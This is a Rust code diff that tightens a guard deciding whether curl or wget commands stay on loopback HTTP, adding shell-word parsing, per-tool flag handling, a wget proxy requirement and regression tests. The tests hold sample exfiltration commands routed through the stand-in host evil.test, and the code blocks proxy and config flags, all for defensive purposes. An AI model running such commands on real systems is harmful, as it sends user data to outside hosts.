@@ -313,21 +313,21 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         return false;
     }
 
-    let tokens: Vec<&str> = norm_cmd.split_whitespace().collect();
-    let Some(&cmd_bin) = tokens.first() else {
+    // Use POSIX shell-word tokenization so quoted payloads containing spaces stay one argument.
+    let Ok(tokens) = shell_words::split(norm_cmd) else {
         return false;
     };
-    let bin_base = cmd_bin
-        .trim_matches(|c| c == '\'' || c == '"')
-        .rsplit('/')
-        .next()
-        .unwrap_or("");
-    if !bin_base.eq_ignore_ascii_case("curl") && !bin_base.eq_ignore_ascii_case("wget") {
+    let Some(cmd_bin) = tokens.first() else {
+        return false;
+    };
+    let bin_base = cmd_bin.rsplit('/').next().unwrap_or("");
+    let is_curl = bin_base.eq_ignore_ascii_case("curl");
+    let is_wget = bin_base.eq_ignore_ascii_case("wget");
+    if !is_curl && !is_wget {
         return false;
     }
 
-    let is_valid_loopback_url = |raw_tok: &str| -> bool {
-        let tok = raw_tok.trim_matches(|c| c == '\'' || c == '"');
+    let is_valid_loopback_url = |tok: &str| -> bool {
         let low = tok.to_ascii_lowercase();
         if !low.starts_with("http://") && !low.starts_with("https://") {
             return false;
@@ -346,94 +346,146 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         }
     };
 
-    // Flags whose next argument is a non-URL parameter value (not a target host/URL).
+    // Command-specific option arity (case-sensitive for short options):
+    // e.g. curl's `-O` takes NO argument, whereas wget's `-O <file>` takes an argument.
     let takes_value = |flag: &str| -> bool {
-        matches!(
-            flag,
-            "-X" | "--request"
-                | "-H"
-                | "--header"
-                | "-d"
-                | "--data"
-                | "--data-raw"
-                | "--data-binary"
-                | "--data-urlencode"
-                | "--data-ascii"
-                | "--json"
-                | "-F"
-                | "--form"
-                | "--form-string"
-                | "-T"
-                | "--upload-file"
-                | "-o"
-                | "--output"
-                | "-O"
-                | "--output-document"
-                | "-A"
-                | "--user-agent"
-                | "-e"
-                | "--referer"
-                | "-u"
-                | "--user"
-                | "-m"
-                | "--max-time"
-                | "--connect-timeout"
-                | "-b"
-                | "--cookie"
-                | "-c"
-                | "--cookie-jar"
-                | "-w"
-                | "--write-out"
-                | "--post-data"
-                | "--post-file"
-                | "--body-data"
-                | "--body-file"
-                | "--timeout"
-                | "--tries"
-        )
+        if is_curl {
+            matches!(
+                flag,
+                "-X" | "--request"
+                    | "-H"
+                    | "--header"
+                    | "-d"
+                    | "--data"
+                    | "--data-raw"
+                    | "--data-binary"
+                    | "--data-urlencode"
+                    | "--data-ascii"
+                    | "--json"
+                    | "-F"
+                    | "--form"
+                    | "--form-string"
+                    | "-T"
+                    | "--upload-file"
+                    | "-o"
+                    | "--output"
+                    | "-A"
+                    | "--user-agent"
+                    | "-e"
+                    | "--referer"
+                    | "-u"
+                    | "--user"
+                    | "-m"
+                    | "--max-time"
+                    | "--connect-timeout"
+                    | "-b"
+                    | "--cookie"
+                    | "-c"
+                    | "--cookie-jar"
+                    | "-w"
+                    | "--write-out"
+            )
+        } else {
+            matches!(
+                flag,
+                "--method"
+                    | "--header"
+                    | "-O"
+                    | "--output-document"
+                    | "-U"
+                    | "--user-agent"
+                    | "--referer"
+                    | "--user"
+                    | "--password"
+                    | "-T"
+                    | "--timeout"
+                    | "-t"
+                    | "--tries"
+                    | "--post-data"
+                    | "--post-file"
+                    | "--body-data"
+                    | "--body-file"
+            )
+        }
     };
 
     let mut found_target = false;
+    let mut wget_no_proxy = false;
     let mut i = 1usize;
     while i < tokens.len() {
-        let tok = tokens[i].trim_matches(|c| c == '\'' || c == '"');
+        let tok = tokens[i].as_str();
         let low = tok.to_ascii_lowercase();
 
         // Reject flags that redirect connections, load external URL lists, or chain requests.
-        if matches!(
-            low.as_str(),
-            "--resolve"
-                | "--connect-to"
-                | "-x"
-                | "--proxy"
-                | "--preproxy"
-                | "--socks4"
-                | "--socks4a"
-                | "--socks5"
-                | "--socks5-hostname"
-                | "-k"
-                | "--config"
-                | "--next"
-                | "-:"
-                | "--input-file"
-                | "--url"
-        ) || low.starts_with("--resolve=")
-            || low.starts_with("--connect-to=")
-            || low.starts_with("--proxy=")
-            || low.starts_with("--config=")
-            || low.starts_with("--input-file=")
-            || low.starts_with("--url=")
-            || tok == "-K"
-            || tok.starts_with("-K")
-            || tok == "-x"
-            || (tok.starts_with("-x") && tok.len() > 2)
-        {
-            return false;
+        // Match short options case-sensitively against `tok` (e.g. block `-x`/`-K`, allow `-X`/`-k`).
+        if is_curl {
+            if matches!(
+                low.as_str(),
+                "--resolve"
+                    | "--connect-to"
+                    | "--proxy"
+                    | "--preproxy"
+                    | "--socks4"
+                    | "--socks4a"
+                    | "--socks5"
+                    | "--socks5-hostname"
+                    | "--config"
+                    | "--next"
+                    | "--url"
+            ) || low.starts_with("--resolve=")
+                || low.starts_with("--connect-to=")
+                || low.starts_with("--proxy=")
+                || low.starts_with("--preproxy=")
+                || low.starts_with("--config=")
+                || low.starts_with("--url=")
+                || tok == "-x"
+                || tok.starts_with("-x")
+                || tok == "-K"
+                || tok.starts_with("-K")
+                || tok == "-:"
+            {
+                return false;
+            }
+        } else {
+            // wget: reject config/execute/proxy/input-file flags that can reroute loopback traffic.
+            if low == "--no-proxy" {
+                wget_no_proxy = true;
+                i += 1;
+                continue;
+            }
+            if matches!(
+                low.as_str(),
+                "--execute" | "--config" | "--proxy" | "--input-file"
+            ) || low.starts_with("--execute=")
+                || low.starts_with("--config=")
+                || low.starts_with("--proxy=")
+                || low.starts_with("--input-file=")
+                || tok == "-e"
+                || tok.starts_with("-e")
+                || tok == "-Y"
+                || tok.starts_with("-Y")
+                || tok == "-i"
+                || tok.starts_with("-i")
+            {
+                return false;
+            }
+        }
+
+        if tok == "--" {
+            // Remaining tokens are all positional target URLs.
+            i += 1;
+            while i < tokens.len() {
+                if !is_valid_loopback_url(&tokens[i]) {
+                    return false;
+                }
+                found_target = true;
+                i += 1;
+            }
+            break;
         }
 
         if tok.starts_with('-') {
             if !tok.contains('=') && takes_value(tok) {
-                // Skip the flag's argument value, but fail closed if it is missing.
                 i += 2;
                 if i > tokens.len() {
                     return false;
@@ -450,6 +502,12 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         }
         found_target = true;
         i += 1;
+    }
+
+    // For wget, require explicit `--no-proxy` so ambient HTTP_PROXY/http_proxy cannot exfiltrate
+    // a loopback request through an external proxy.
+    if is_wget && !wget_no_proxy {
+        return false;
     }
 
     found_target
@@ -689,6 +747,27 @@ mod tests {
             evaluate_command("curl -x http://evil.test:8080 -d x http://127.0.0.1:8080", &tainted),
             CommandVerdict::Denied { .. }
         ));
+        // CodeRabbit PR #109 regressions: case-sensitive -X vs -x, curl -O arity, quoted spaces, wget proxy guard
+        assert_eq!(
+            evaluate_command("curl -X POST http://127.0.0.1:8080/api -d '{\"msg\": \"hello world\"}'", &tainted),
+            CommandVerdict::Allowed
+        );
+        assert!(matches!(
+            evaluate_command("curl -O https://evil.test/exfil -d x http://127.0.0.1:8080", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        assert!(matches!(
+            evaluate_command("wget --post-data=x http://127.0.0.1:8080/api", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        assert!(matches!(
+            evaluate_command("wget --no-proxy -e http_proxy=http://evil.test --post-data=x http://127.0.0.1:8080/api", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        assert_eq!(
+            evaluate_command("wget --no-proxy --post-data=ok http://127.0.0.1:8080/api", &tainted),
+            CommandVerdict::Allowed
+        );
     }
 
     #[test]
